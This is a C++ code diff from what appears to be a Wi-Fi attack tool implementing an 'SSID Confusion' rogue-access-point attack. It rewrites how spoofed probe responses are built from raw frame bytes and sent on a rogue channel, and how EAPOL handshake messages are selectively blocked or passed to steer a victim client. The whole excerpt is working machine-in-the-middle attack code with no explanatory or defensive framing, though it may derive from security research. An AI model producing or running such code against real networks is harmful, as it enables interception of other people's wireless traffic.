@@ -23,10 +23,11 @@ FrameProcess SsidConfusion::handle_probe(const MacAddr addr2, const PDU *pdu, co
 		const bool directed = dot11.addr1() == MacAddr(ap.get(SK::mac));
 		const bool wildcard = dot11.addr1() == HWAddress<6>::broadcast;
 		if(!directed && !wildcard) return STOP;
-		probe_resp->addr1(tins_mac(addr2));
-		const unique_ptr<Dot11ProbeResponse> resp(probe_resp->clone());
-		resp->addr1(tins_mac(addr2));
-		send_to_rogue(*resp);
+		frame_raw_t resp = probe_resp;
+		const uint16_t prt_len = radiotap::get_rt_len(resp);
+		if(resp.size() >= prt_len + offsetof(dot11::MgmtHdr, addr1) + 6)
+			ranges::copy(addr2.bytes, resp.begin() + static_cast<ptrdiff_t>(prt_len + offsetof(dot11::MgmtHdr, addr1)));
+		send_to_rogue(resp);
 		display_traffic(*pdu, "Rogue channel", " -- Replied");
 		if(addr2 == MacAddr(sta.get(SK::mac)) && client_state.get_state() < ClientState::Authenticated)
 			client_state.update_state(ClientState::Finding);
@@ -58,7 +59,7 @@ FrameProcess SsidConfusion::handle_open_auth(const MacAddr &addr2, Dot11 &dot11)
 }
 FrameProcess SsidConfusion::handle_eapol_rogue(const MacAddr addr2, const PDU &pdu, const frame_raw_t &raw) const {
 	// EAPOL STA -> AP
-	if(addr2 == MacAddr(sta.get(SK::mac)) && is_eapol(pdu)) {
+	if(addr2 == MacAddr(sta.get(SK::mac)) && is_eapol(raw)) {
 		const auto msg = get_eapol_msg_num(raw);
 		if(msg == EapolMsg::Msg1 || msg == EapolMsg::Msg3) return STOP; //block cycles
 		if(msg == EapolMsg::Msg2 || msg == EapolMsg::Msg4) return CONTINUE;
@@ -103,7 +104,7 @@ void SsidConfusion::handle_rx_rogue_chan(const frame_raw_t &raw) {
 	if(rt.present() & RadioTap::CHANNEL &&
 		rt.channel_freq() != dot11::channel_to_freq(netconfig.rogue_channel))
 		return;
-	const auto [addr1, addr2] = get_addrs(rt, raw);
+	const auto [addr1, addr2] = get_addrs(raw);
 	power_mgmt_response_rogue(addr2, raw);
 	if(dot11->type() == dot11::TYPE_CTRL) return;
 	if(dot11->find_pdu<Dot11Beacon>()) return;
